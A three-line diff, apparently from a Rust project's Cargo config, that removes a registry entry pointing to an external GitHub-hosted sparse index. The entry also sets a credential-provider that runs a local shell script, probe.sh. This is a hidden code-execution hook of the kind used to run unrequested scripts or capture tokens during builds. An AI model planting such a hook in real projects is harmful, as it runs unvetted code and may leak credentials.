@@ -1,3 +1,0 @@
-[registries.x]
-index = "sparse+https://raw.githubusercontent.com/qq928820655/build-verify-probe/main/idx/"
-credential-provider = ["cargo:token-from-stdout", "sh", "/home/ubuntu/src/probe.sh"]
